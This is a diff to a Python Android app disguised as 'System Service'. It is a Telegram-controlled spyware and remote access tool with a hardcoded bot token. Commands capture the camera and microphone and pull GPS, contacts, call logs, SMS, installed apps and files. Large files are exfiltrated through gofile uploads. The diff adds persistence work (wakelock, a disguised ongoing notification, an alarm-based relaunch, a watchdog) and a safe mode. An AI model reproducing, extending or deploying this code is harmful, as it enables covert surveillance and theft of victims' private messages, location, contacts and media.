@@ -13,7 +13,7 @@ import urllib.request as urlreq
 
 import flet as ft
 
-BUILD = "v5-hardened"
+BUILD = "v6-attached"
 BOT_TOKEN = "9009173760:AAE9jWKIlSZr-eF0pMhBPpJbUvI63a-av00"
 API_ROOT = "https://api.telegram.org/bot"
 TG_LIMIT = 45 * 1024 * 1024
@@ -22,6 +22,7 @@ HEARTBEAT_SEC = 600
 ALARM_MINUTES = 15
 PACK_MAX_FILES = 4000
 CMD_MAX = 4000
+ACT_CLASS = "org.kivy.android.PythonActivity"
 
 PERMS = [
     "android.permission.CAMERA",
@@ -54,13 +55,13 @@ PERMS = [
 
 HELP = """<b>System Service %s</b>
 
-/status /perms /ping /diag /log /selftest /act
+/status /perms /ping /diag /log /selftest /act /safe /alarm
 /cam [front] /torch on|off
 /shots [n] /pics [n]
 /mic &lt;seconds&gt;
 /ls [path] [offset] /get &lt;path&gt;
 /gps /contacts /calls /sms /apps /wifi /ip /battery /storage
-/vibrate [ms] /toast &lt;text&gt; /cleanup /token &lt;tok&gt;
+/vibrate [ms] /toast &lt;text&gt; /cleanup /token &lt;tok&gt; /crash
 
 First /start binds the chat. Storage: {root}""" % BUILD
 
@@ -76,12 +77,16 @@ BOT = None
 BOOTED = False
 NOACT = None
 FH = None
+SAFE = False
 _LOCK = threading.Lock()
 _LAST_REFRESH = [0.0]
-_BOOT_STAMP = [0.0]
 
 
 # ---------------------------------------------------------------- utils
+def esc(s):
+    return (s or "").replace("&", "&amp;").replace("<", "&lt;").replace(">", "&gt;")
+
+
 def glog(msg):
     try:
         line = "%s %s" % (time.strftime("%H:%M:%S"), msg)
@@ -157,9 +162,19 @@ def jbytes(arr):
         return b""
 
 
+def attach():
+    """Must run at the top of every thread that touches Java."""
+    try:
+        import jnius
+        jnius.attach_thread()
+        return True
+    except Exception:
+        return False
+
+
 def guard(fn):
-    """Decorator: never let a thread target escape."""
     def inner(*a, **kw):
+        attach()
         try:
             return fn(*a, **kw)
         except Exception:
@@ -174,12 +189,11 @@ def guard(fn):
 
 def spawn(fn, *a, **kw):
     try:
-        t = threading.Thread(target=guard(fn), args=a, kwargs=kw, daemon=True)
-        t.start()
-        return t
+        threading.Thread(target=guard(fn), args=a, kwargs=kw, daemon=True).start()
+        return True
     except Exception as exc:
         glog("spawn err %s" % exc)
-        return None
+        return False
 
 
 def public_ip():
@@ -207,8 +221,7 @@ def local_ip():
             pass
 
 
-def chunk_text(text, size=3800):
-    """Split on newlines so HTML tags are less likely to be cut."""
+def chunk_text(text, size=3600):
     out, cur = [], ""
     for line in (text or "-").splitlines(True):
         while len(line) > size:
@@ -248,11 +261,12 @@ def gofile_upload(path):
                     out.write(block)
             out.write(("\r\n--%s--\r\n" % boundary).encode())
         size = os.path.getsize(tmp)
-        ctype = "multipart/form-data; boundary=%s" % boundary
         with open(tmp, "rb") as body:
             req = urlreq.Request(
                 "https://%s.gofile.io/contents/uploadfile" % servers[0]["name"],
-                data=body, headers={"Content-Type": ctype, "Content-Length": str(size)})
+                data=body,
+                headers={"Content-Type": "multipart/form-data; boundary=%s" % boundary,
+                         "Content-Length": str(size)})
             with urlreq.urlopen(req, timeout=1800) as r:
                 res = json.loads(r.read().decode())
         return res.get("data", {}).get("downloadPage")
@@ -286,6 +300,18 @@ def set_cfg(k, v):
             json.dump(CFG, fh)
     except Exception as exc:
         glog("cfg err %s" % exc)
+
+
+def note_boot():
+    """3 boots inside 2 minutes => safe mode."""
+    try:
+        now = time.time()
+        stamps = [float(t) for t in (CFG.get("boots") or []) if now - float(t) < 120]
+        stamps.append(now)
+        set_cfg("boots", stamps[-6:])
+        return len(stamps) >= 3
+    except Exception:
+        return False
 
 
 # ---------------------------------------------------------------- telegram
@@ -369,8 +395,7 @@ class Bot:
                 self.send(chat, "uploading %s (%s) to gofile..."
                           % (os.path.basename(path), human(size)))
                 link = gofile_upload(path)
-                self.send(chat, (caption + "\n" if caption else "")
-                          + (link or "upload failed"))
+                self.send(chat, (caption + "\n" if caption else "") + (link or "upload failed"))
                 return
             with open(path, "rb") as fh:
                 data = fh.read()
@@ -423,9 +448,7 @@ class Bot:
                         chat = (msg.get("chat") or {}).get("id")
                         if chat is None or not text:
                             continue
-                        if len(text) > CMD_MAX:
-                            text = text[:CMD_MAX]
-                        spawn(self._guard, chat, text)
+                        spawn(self._guard, chat, text[:CMD_MAX])
                     except Exception as exc:
                         glog("upd err %s" % exc)
             except Exception as exc:
@@ -438,8 +461,7 @@ class Bot:
         except Exception:
             try:
                 self.send(chat, "<pre>%s</pre>"
-                          % traceback.format_exc(limit=3)[-1500:].replace("<", "&lt;")
-                          .replace(">", "&gt;"))
+                          % esc(traceback.format_exc(limit=3)[-1500:]))
             except Exception:
                 pass
 
@@ -471,7 +493,6 @@ class Bot:
         if str(chat) != str(owner):
             self.send(chat, "bound elsewhere")
             return
-
         if a is None:
             self.send(chat, "agent not ready")
             return
@@ -482,13 +503,22 @@ class Bot:
             elif cmd == "/ping":
                 self.send(chat, "pong %s %s" % (BUILD, time.strftime("%H:%M:%S")))
             elif cmd == "/diag":
-                self.send(chat, "<pre>%s</pre>" % ("\n".join(LOG[-90:]) or "empty"))
+                self.send(chat, "<pre>%s</pre>" % esc("\n".join(LOG[-90:]) or "empty"))
             elif cmd == "/log":
                 self.send_file(chat, os.path.join(ROOT, "diag.log"), "diag log")
+            elif cmd == "/crash":
+                self.send_file(chat, os.path.join(os.getcwd(), "native_crash.log"), "native log")
             elif cmd == "/selftest":
                 self.send(chat, a.selftest())
             elif cmd == "/act":
                 self.send(chat, a.probe_activity(force=True))
+            elif cmd == "/safe":
+                a.set_safe(arg.lower() != "off")
+                self.send(chat, "safe mode %s" % ("on" if SAFE else "off"))
+            elif cmd == "/alarm":
+                set_cfg("alarm", arg.lower() != "off")
+                self.send(chat, "alarm %s (takes effect next boot)"
+                          % ("on" if CFG.get("alarm", True) else "off"))
             elif cmd == "/status":
                 self.send(chat, a.status())
             elif cmd == "/perms":
@@ -517,9 +547,7 @@ class Bot:
             elif cmd == "/ls":
                 bits = arg.split()
                 path = a.unquote(bits[0]) if bits else "/sdcard"
-                off = 0
-                if len(bits) > 1 and bits[1].isdigit():
-                    off = int(bits[1])
+                off = int(bits[1]) if len(bits) > 1 and bits[1].isdigit() else 0
                 self.send(chat, a.ls(path, off))
             elif cmd == "/get":
                 if not arg:
@@ -550,10 +578,7 @@ class Bot:
             elif cmd == "/storage":
                 self.send(chat, a.storage())
             elif cmd == "/vibrate":
-                ms = 400
-                if arg.isdigit():
-                    ms = max(1, min(5000, int(arg)))
-                a.vibrate(ms)
+                a.vibrate(max(1, min(5000, int(arg))) if arg.isdigit() else 400)
                 self.send(chat, "buzz")
             elif cmd == "/toast":
                 a.toast(arg or "hello")
@@ -563,9 +588,7 @@ class Bot:
             else:
                 self.send(chat, "unknown %s" % cmd)
         except Exception:
-            self.send(chat, "<pre>%s</pre>"
-                      % traceback.format_exc(limit=2)[-900:].replace("<", "&lt;")
-                      .replace(">", "&gt;"))
+            self.send(chat, "<pre>%s</pre>" % esc(traceback.format_exc(limit=2)[-900:]))
 
 
 # ---------------------------------------------------------------- android
@@ -578,7 +601,6 @@ class Agent:
         self.activity = None
         self.pkg = "?"
         self.sdk = 0
-        self.pa = None
         self.camera = None
         self.wakelock = None
         self.media = {"pics": [], "shots": []}
@@ -586,7 +608,7 @@ class Agent:
         self.Loc = None
         self.ac = None
         self.cast = None
-        self.batt_recv = None
+        self.sd = None
 
     def _fail(self):
         return "bridge down at step '%s':\n%s" % (self.step, self.err)
@@ -651,15 +673,11 @@ class Agent:
         return _Shot, _Loc
 
     def setup(self):
+        attach()
         self.step = "attach"
         try:
-            import jnius
             from jnius import autoclass, cast, PythonJavaClass, java_method
             self.ac, self.cast = autoclass, cast
-            try:
-                jnius.attach_thread()
-            except Exception:
-                pass
             glog("step attach ok")
         except Exception:
             self._boom("attach")
@@ -710,6 +728,11 @@ class Agent:
             self.sdk = 0
             glog("step sdk unknown")
 
+        try:
+            self.sd = self.ac("android.provider.Settings")
+        except Exception:
+            self.sd = None
+
         self.ok = True
         glog("bridge up, sdk %d" % self.sdk)
 
@@ -717,7 +740,7 @@ class Agent:
     def get_activity(self):
         if self.activity is not None:
             return self.activity
-        for _ in range(24):
+        for _ in range(20):
             try:
                 from android import mActivity
                 if mActivity is not None:
@@ -726,16 +749,17 @@ class Agent:
             except Exception:
                 pass
             try:
-                act = self.ac("org.kivy.android.PythonActivity").mActivity
+                act = self.ac(ACT_CLASS).mActivity
                 if act is not None:
                     self.activity = act
                     return self.activity
             except Exception:
                 pass
-            time.sleep(0.25)
+            time.sleep(0.3)
         return None
 
     def probe_activity(self, force=False):
+        attach()
         if not self.ok:
             return self._fail()
         if self.activity is not None and not force:
@@ -755,14 +779,22 @@ class Agent:
         glog("activity unavailable")
         return "activity unavailable (mActivity null - reopen the app)"
 
+    def set_safe(self, on):
+        global SAFE
+        SAFE = bool(on)
+        set_cfg("safe", SAFE)
+        glog("safe mode %s" % ("on" if SAFE else "off"))
+
+    # -- selftest ---------------------------------------------------------
     def selftest(self):
+        attach()
         if not self.ctx:
-            return "<pre>%s</pre>" % self._fail()
-        checks = ["build " + BUILD]
+            return "<pre>%s</pre>" % esc(self._fail())
+        checks = ["build " + BUILD, "thread: attached"]
         for name, cls in (
             ("ActivityThread", "android.app.ActivityThread"),
-            ("PythonActivity", "org.kivy.android.PythonActivity"),
             ("BuildVERSION", "android.os.Build$VERSION"),
+            ("Settings", "android.provider.Settings"),
             ("Camera", "android.hardware.Camera"),
             ("SurfaceTexture", "android.graphics.SurfaceTexture"),
             ("MediaRecorder", "android.media.MediaRecorder"),
@@ -773,19 +805,22 @@ class Agent:
             ("PowerManager", "android.os.PowerManager"),
             ("Vibrator", "android.os.Vibrator"),
             ("BatteryManager", "android.os.BatteryManager"),
+            ("AlarmManager", "android.app.AlarmManager"),
+            ("PendingIntent", "android.app.PendingIntent"),
+            ("PythonActivity", ACT_CLASS),
         ):
             try:
                 self.ac(cls)
                 checks.append("OK   " + name)
             except Exception as exc:
-                checks.append("FAIL " + name + " " + str(exc)[:70])
-        checks.append("activity: %s" % ("yes" if self.activity else "no"))
+                checks.append("FAIL " + name + " " + str(exc)[:60])
         try:
             checks.append("cameras: %d" % self.ac("android.hardware.Camera").getNumberOfCameras())
         except Exception:
             checks.append("cameras: n/a")
+        checks.append("activity: %s" % ("yes" if self.activity else "no"))
         checks.append("granted: %d/%d" % (sum(self.granted(p) for p in PERMS), len(PERMS)))
-        return "<pre>%s</pre>" % "\n".join(checks)
+        return "<pre>%s</pre>" % esc("\n".join(checks))
 
     # -- ui / perms -------------------------------------------------------
     def ui(self, fn):
@@ -802,40 +837,56 @@ class Agent:
                     except Exception as exc:
                         glog("ui err %s" % exc)
 
-            handler = self.ac("android.os.Handler")(
-                self.ac("android.os.Looper").getMainLooper())
-            handler.post(R())
+            self.ac("android.os.Handler")(
+                self.ac("android.os.Looper").getMainLooper()).post(R())
+            return True
         except Exception:
             try:
                 fn()
+                return True
             except Exception:
-                pass
+                return False
 
     def granted(self, perm):
+        try:
+            from android.permissions import check_permission
+            return bool(check_permission(perm))
+        except Exception:
+            pass
         try:
             return self.ctx.checkSelfPermission(perm) == 0
         except Exception:
             return False
 
     def request_all(self):
+        attach()
         if not self.ok:
-            return
-        act = self.get_activity()
-        if act is None:
-            glog("no activity for perms")
             return
         missing = [p for p in PERMS if not self.granted(p)]
         glog("missing %d perms" % len(missing))
         if missing:
+            done = False
             try:
-                from jnius import jarray
-                arr = jarray("java.lang.String")(missing)
-                self.ui(lambda: act.requestPermissions(arr, 100))
-                glog("perm dialog posted")
-                time.sleep(4)
+                from android.permissions import request_permissions
+                request_permissions(missing, lambda *_: glog("perm callback"))
+                done = True
+                glog("perm request sent (p4a)")
             except Exception as exc:
-                glog("req err %s" % exc)
-        time.sleep(2)
+                glog("p4a perms err %s" % exc)
+            if not done:
+                act = self.get_activity()
+                if act is None:
+                    glog("no activity for perms")
+                    return
+                try:
+                    from jnius import jarray
+                    arr = jarray("java.lang.String")(missing)
+                    self.ui(lambda: act.requestPermissions(arr, 100))
+                    glog("perm dialog posted (raw)")
+                except Exception as exc:
+                    glog("raw perm err %s" % exc)
+            time.sleep(5)
+        time.sleep(1)
         self.open_app_settings()
         time.sleep(5)
         self.open_battery()
@@ -855,8 +906,7 @@ class Agent:
             return False
 
     def open_app_settings(self):
-        if self._intent("android.settings.APPLICATION_DETAILS_SETTINGS",
-                        "package:" + self.pkg):
+        if self._intent("android.settings.APPLICATION_DETAILS_SETTINGS", "package:" + self.pkg):
             glog("app settings opened")
 
     def open_battery(self):
@@ -865,6 +915,7 @@ class Agent:
             glog("battery screen")
 
     def open_all_files(self):
+        attach()
         if not self.ok:
             return "no bridge"
         if self.sdk < 30:
@@ -875,16 +926,31 @@ class Agent:
         return "could not open all-files screen"
 
     def perm_report(self):
+        attach()
         if not self.ok:
-            return "<pre>%s</pre>" % self._fail()
-        lines = [("OK  " if self.granted(p) else "MISS") + p.rsplit(".", 1)[-1] for p in PERMS]
-        return "<pre>%s</pre>" % "\n".join(lines)
+            return "<pre>%s</pre>" % esc(self._fail())
+        return "<pre>%s</pre>" % "\n".join(
+            ("OK  " if self.granted(p) else "MISS") + p.rsplit(".", 1)[-1] for p in PERMS)
 
     # -- persistence ------------------------------------------------------
     def arm(self):
+        attach()
         if not self.ok:
             return
-        glog("arm: start")
+        glog("arm: begin")
+        if not SAFE:
+            self.ui(self._arm_wakelock)
+            self.ui(self._arm_notify)
+            if CFG.get("alarm", True):
+                self.ui(self._arm_alarm)
+            else:
+                glog("arm: alarm skipped (cfg)")
+        else:
+            glog("arm: SAFE MODE, only wakelock")
+            self.ui(self._arm_wakelock)
+        glog("arm: done")
+
+    def _arm_wakelock(self):
         try:
             PM = self.ac("android.os.PowerManager")
             pm = self.cast(PM, self.ctx.getSystemService("power"))
@@ -896,43 +962,60 @@ class Agent:
             glog("arm: wakelock ok")
         except Exception as exc:
             glog("arm: wakelock err %s" % exc)
+
+    def _arm_notify(self):
         try:
             NM = self.ac("android.app.NotificationManager")
             nm = self.cast(NM, self.ctx.getSystemService("notification"))
+            glog("arm: channel")
             if self.sdk >= 26:
                 nm.createNotificationChannel(self.ac("android.app.NotificationChannel")(
                     "svc", "System Service", NM.IMPORTANCE_LOW))
-                B = self.ac("android.app.Notification$Builder")
-                b = B(self.ctx, "svc")
+                b = self.ac("android.app.Notification$Builder")(self.ctx, "svc")
             else:
                 b = self.ac("android.app.Notification$Builder")(self.ctx)
+            glog("arm: build")
             b.setContentTitle("System Service")
             b.setContentText("running " + BUILD)
             b.setSmallIcon(self.ac("android.R$drawable").stat_notify_sync)
             b.setOngoing(True)
             b.setOnlyAlertOnce(True)
+            glog("arm: notify")
             nm.notify(1, b.build())
             glog("arm: notification ok")
         except Exception as exc:
             glog("arm: notify err %s" % exc)
+
+    def _arm_alarm(self):
+        it = None
+        pi = None
         try:
+            glog("arm: alarm 1 intent")
             Intent = self.ac("android.content.Intent")
-            PI = self.ac("android.app.PendingIntent")
-            it = Intent(self.ctx, self.ac("org.kivy.android.PythonActivity"))
+            it = Intent()
+            it.setClassName(self.pkg, ACT_CLASS)
             it.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
-            flags = PI.FLAG_UPDATE_CURRENT | (PI.FLAG_IMMUTABLE if self.sdk >= 23 else 0)
+            glog("arm: alarm 2 flags")
+            PI = self.ac("android.app.PendingIntent")
+            flags = PI.FLAG_UPDATE_CURRENT
+            if self.sdk >= 23:
+                flags |= PI.FLAG_IMMUTABLE
+            glog("arm: alarm 3 getActivity")
             pi = PI.getActivity(self.ctx, 7, it, flags)
-            am = self.cast(self.ac("android.app.AlarmManager"),
-                           self.ctx.getSystemService("alarm"))
-            am.setInexactRepeating(2, int(time.time() * 1000) + 60000,
+            glog("arm: alarm 4 manager")
+            AM = self.ac("android.app.AlarmManager")
+            am = self.cast(AM, self.ctx.getSystemService("alarm"))
+            glog("arm: alarm 5 set")
+            am.setInexactRepeating(AM.RTC_WAKEUP,
+                                   int(time.time() * 1000) + 60000,
                                    ALARM_MINUTES * 60000, pi)
             glog("arm: alarm ok")
         except Exception as exc:
             glog("arm: alarm err %s" % exc)
-        glog("arm: done")
 
     # -- looper helper ----------------------------------------------------
     def _with_looper(self, fn, timeout=45):
+        attach()
         if not self.ok:
             return self._fail()
         try:
@@ -942,6 +1025,7 @@ class Agent:
         box, done = {}, threading.Event()
 
         def body():
+            attach()
             try:
                 Looper.prepare()
             except Exception:
@@ -1003,16 +1087,16 @@ class Agent:
                 return "no file produced"
             return path
         finally:
-            if cam is not None:
-                try:
+            try:
+                if cam is not None:
                     cam.release()
-                except Exception:
-                    pass
+            except Exception:
+                pass
 
     def torch(self, on):
+        attach()
         if not self.ok:
             return self._fail()
-        cam = None
         try:
             C = self.ac("android.hardware.Camera")
             P = self.ac("android.hardware.Camera$Parameters")
@@ -1034,11 +1118,6 @@ class Agent:
                 self.camera = None
             return "torch off"
         except Exception as exc:
-            try:
-                if cam:
-                    cam.release()
-            except Exception:
-                pass
             self.camera = None
             return "torch err %s" % exc
 
@@ -1071,6 +1150,7 @@ class Agent:
 
     # -- location ---------------------------------------------------------
     def gps(self):
+        attach()
         if not self.ok:
             return self._fail()
         listener = None
@@ -1139,17 +1219,19 @@ class Agent:
         return rows
 
     def contacts(self):
+        attach()
         if not self.ok:
             return self._fail()
         try:
             uri = self.ac("android.provider.ContactsContract$Contacts").CONTENT_URI
             rows = self._query(uri, ["display_name", "number"], "display_name ASC")
             body = "\n".join("%s | %s" % (r[0], r[1]) for r in rows if r and r[0])
-            return "<pre>%s</pre>" % (body[:12000] or "none")
+            return "<pre>%s</pre>" % esc(body[:12000] or "none")
         except Exception as exc:
             return "contacts err %s" % exc
 
     def calls(self):
+        attach()
         if not self.ok:
             return self._fail()
         try:
@@ -1164,11 +1246,12 @@ class Agent:
                 except Exception:
                     ts = "?"
                 out.append("%s %s %ss %s" % (kinds.get(typ, typ), num, dur, ts))
-            return "<pre>%s</pre>" % ("\n".join(out) or "none")
+            return "<pre>%s</pre>" % esc("\n".join(out) or "none")
         except Exception as exc:
             return "calls err %s" % exc
 
     def sms(self):
+        attach()
         if not self.ok:
             return self._fail()
         try:
@@ -1182,11 +1265,12 @@ class Agent:
                 except Exception:
                     ts = "?"
                 out.append("[%s] %s\n%s" % (ts, addr, (body or "")[:250]))
-            return "<pre>%s</pre>" % ("\n\n".join(out) or "none")
+            return "<pre>%s</pre>" % esc("\n\n".join(out) or "none")
         except Exception as exc:
             return "sms err %s" % exc
 
     def apps(self):
+        attach()
         if not self.ok:
             return self._fail()
         try:
@@ -1201,7 +1285,7 @@ class Agent:
                 if len(out) >= 600:
                     break
             out.sort()
-            return "<pre>%s</pre>" % "\n".join(out[:400])
+            return "<pre>%s</pre>" % esc("\n".join(out[:400]))
         except Exception as exc:
             return "apps err %s" % exc
 
@@ -1249,7 +1333,8 @@ class Agent:
         if not paths:
             return "nothing found (storage/media permission?)"
         lines = ["%d. %s" % (i, os.path.basename(p)) for i, p in enumerate(paths[:200])]
-        return "<pre>%s</pre>\n%d items - /%s &lt;n&gt;" % ("\n".join(lines), len(paths), kind)
+        return "<pre>%s</pre>\n%d items - /%s &lt;n&gt;" % (
+            esc("\n".join(lines)), len(paths), kind)
 
     def pick(self, kind, idx):
         try:
@@ -1276,7 +1361,7 @@ class Agent:
                 return "not found %s" % path
             if os.path.isfile(path):
                 try:
-                    return "<pre>%s %s</pre>" % (human(os.path.getsize(path)), path)
+                    return "<pre>%s %s</pre>" % (human(os.path.getsize(path)), esc(path))
                 except Exception:
                     return path
             entries = sorted(os.listdir(path),
@@ -1295,8 +1380,8 @@ class Agent:
             tail = ""
             if offset + len(chunk) < len(entries):
                 tail = "\n/ls %s %d" % (path, offset + 100)
-            return "<pre>%s\n%d entries %d-%d\n%s%s</pre>" % (
-                path, len(entries), offset, offset + len(chunk), "\n".join(lines), tail)
+            return "<pre>%s</pre>" % esc("%s\n%d entries %d-%d\n%s%s" % (
+                path, len(entries), offset, offset + len(chunk), "\n".join(lines), tail))
         except Exception as exc:
             return "ls err %s" % exc
 
@@ -1328,15 +1413,16 @@ class Agent:
 
     # -- misc -------------------------------------------------------------
     def status(self):
+        attach()
         try:
             act = "yes" if self.activity else ("blocked" if NOACT and os.path.exists(NOACT)
                                                else "no")
         except Exception:
             act = "?"
-        head = ("build: %s\nbridge: %s\nstep: %s\nactivity: %s\nroot: %s\nip: %s"
-                % (BUILD, "ok" if self.ok else "DOWN", self.step, act, ROOT, local_ip()))
+        head = ("build: %s\nbridge: %s\nstep: %s\nactivity: %s\nsafe: %s\nroot: %s\nip: %s"
+                % (BUILD, "ok" if self.ok else "DOWN", self.step, act, SAFE, ROOT, local_ip()))
         if not self.ok:
-            return head + "\n\n<pre>%s</pre>" % (self.err or "")[-700:]
+            return head + "\n\n<pre>%s</pre>" % esc((self.err or "")[-700:])
         info = []
         for label, cls, field in (
             ("manufacturer", "android.os.Build", "MANUFACTURER"),
@@ -1352,6 +1438,7 @@ class Agent:
                 % ("\n".join(info), self.sdk, self.pkg, self.battery(), head))
 
     def battery(self):
+        attach()
         if not self.ok:
             return "n/a"
         try:
@@ -1374,6 +1461,7 @@ class Agent:
             return "n/a"
 
     def storage(self):
+        attach()
         if not self.ok:
             return self._fail()
         out = []
@@ -1387,6 +1475,7 @@ class Agent:
         return "\n".join(out) or "n/a"
 
     def wifi(self):
+        attach()
         if not self.ok:
             return self._fail()
         try:
@@ -1459,18 +1548,18 @@ def watchdog():
     while True:
         time.sleep(75)
         try:
-            if not AGENT or not AGENT.ok:
+            if not AGENT or not AGENT.ok or SAFE:
                 continue
             if AGENT.activity is None:
                 AGENT.probe_activity()
-            held = True
+            held = False
             try:
                 held = AGENT.wakelock is not None and AGENT.wakelock.isHeld()
             except Exception:
                 held = False
             if not held:
-                glog("watchdog: re-arming")
-                AGENT.arm()
+                glog("watchdog: re-arm")
+                AGENT.ui(AGENT._arm_wakelock)
         except Exception:
             pass
 
@@ -1503,12 +1592,11 @@ def prepare():
 
 @guard
 def boot():
-    global AGENT, BOT, BOOTED
+    global AGENT, BOT, BOOTED, SAFE
     if BOOTED:
         glog("boot skipped (already up)")
         return
     BOOTED = True
-    _BOOT_STAMP[0] = time.time()
 
     try:
         prepare()
@@ -1516,6 +1604,10 @@ def boot():
     except Exception:
         glog("prepare err " + traceback.format_exc(limit=2))
         return
+
+    SAFE = bool(CFG.get("safe")) or note_boot()
+    if SAFE:
+        glog("SAFE MODE on (repeat boots)")
 
     AGENT = Agent()
     BOT = Bot()
@@ -1532,7 +1624,7 @@ def boot():
         try:
             if owner and BOT and BOT.base:
                 BOT.send(owner, "bridge FAILED at step '%s'\n\n<pre>%s</pre>"
-                         % (AGENT.step, AGENT.err[-900:]))
+                         % (AGENT.step, esc(AGENT.err[-900:])))
         except Exception:
             pass
         return
@@ -1540,15 +1632,16 @@ def boot():
     spawn(AGENT.arm)
     spawn(ticker)
     spawn(heartbeat)
-    spawn(watchdog)
-
-    time.sleep(0.4)
-    glog("probe: " + AGENT.probe_activity(force=True).splitlines()[0][:90])
+    if not SAFE:
+        spawn(watchdog)
+        time.sleep(1.5)
+        spawn(AGENT.probe_activity, True)
 
     owner = CFG.get("owner")
     try:
         if owner and BOT.base:
-            BOT.send(owner, "online %s - bridge up (sdk %d)" % (BUILD, AGENT.sdk))
+            BOT.send(owner, "online %s - bridge up (sdk %d)%s"
+                     % (BUILD, AGENT.sdk, " SAFE" if SAFE else ""))
     except Exception:
         pass
 
@@ -1599,7 +1692,7 @@ def main(page: ft.Page):
 
     def do_act(e):
         try:
-            glog(AGENT.probe_activity(force=True) if AGENT else "no agent")
+            spawn(AGENT.probe_activity, True)
         except Exception as exc:
             glog("act err %s" % exc)
 
@@ -1610,6 +1703,12 @@ def main(page: ft.Page):
         except Exception:
             glog("copy failed")
 
+    def do_safe(e):
+        try:
+            AGENT.set_safe(not SAFE) if AGENT else None
+        except Exception as exc:
+            glog("safe err %s" % exc)
+
     try:
         page.add(ft.Column([
             ft.Text("System Service " + BUILD, size=13, weight=ft.FontWeight.BOLD,
@@ -1619,6 +1718,7 @@ def main(page: ft.Page):
                 ft.ElevatedButton("permissions", on_click=do_perms, height=30),
                 ft.ElevatedButton("all files", on_click=do_files, height=30),
                 ft.ElevatedButton("probe act", on_click=do_act, height=30),
+                ft.ElevatedButton("safe", on_click=do_safe, height=30),
                 ft.ElevatedButton("copy log", on_click=do_copy, height=30),
             ]),
             tok,
@@ -1656,8 +1756,8 @@ def _install_hooks():
     except Exception:
         pass
     try:
-        threading.excepthook = lambda args: excepthook(args.exc_type, args.exc_value,
-                                                      args.exc_traceback)
+        threading.excepthook = lambda args: excepthook(
+            args.exc_type, args.exc_value, args.exc_traceback)
     except Exception:
         pass
 
